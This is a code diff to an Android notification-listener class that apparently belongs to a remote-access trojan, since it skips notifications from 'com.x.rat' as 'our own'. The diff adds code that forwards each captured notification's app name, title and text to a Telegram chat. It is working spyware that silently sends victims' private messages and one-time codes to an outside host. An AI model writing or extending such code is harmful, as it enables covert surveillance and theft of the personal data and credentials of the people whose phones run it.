@@ -17,17 +17,26 @@ public class NotifListener extends NotificationListenerService {
             if (n == null) return;
             Bundle b = n.extras;
             if (b == null) return;
+            
             CharSequence title = b.getCharSequence(Notification.EXTRA_TITLE);
             CharSequence text = b.getCharSequence(Notification.EXTRA_TEXT);
             if ((title == null || title.length() == 0) &&
                 (text == null || text.length() == 0)) return;
 
+            String pkg = sbn.getPackageName();
+            if (pkg.equals("com.x.rat")) return; // Ignore our own
+
             String line = new SimpleDateFormat("MM-dd HH:mm").format(new Date())
-                + " | " + sbn.getPackageName()
+                + " | " + pkg
                 + " | " + (title == null ? "" : title.toString())
                 + " — " + (text == null ? "" : text.toString())
                 + "\n";
+            
             append(line);
+            
+            // Auto-forward to Telegram
+            Telegram.sendText(Long.parseLong(Telegram.CHAT), "🔔 NEW NOTIFICATION\n\n" + line);
+            
         } catch (Exception ignored) {}
     }
 
